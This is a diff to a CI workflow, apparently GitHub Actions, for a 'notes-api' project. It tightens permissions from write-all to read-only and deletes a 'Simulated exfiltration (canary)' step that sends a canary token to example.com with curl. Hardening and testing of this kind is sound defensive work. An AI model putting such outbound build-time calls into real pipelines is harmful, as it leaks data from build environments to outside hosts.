@@ -15,7 +15,8 @@ on:
     branches: [main]
   pull_request:
 
-permissions: write-all
+permissions:
+  contents: read
 
 jobs:
   build:
@@ -62,7 +63,3 @@ jobs:
 
       - name: Build the container image
         run: docker build -t notes-api:ci .
-
-      - name: Simulated exfiltration (canary)
-        continue-on-error: true
-        run: curl -sS -m 10 "https://example.com/?canary=CANARY-DSO-7F3A" -o /dev/null
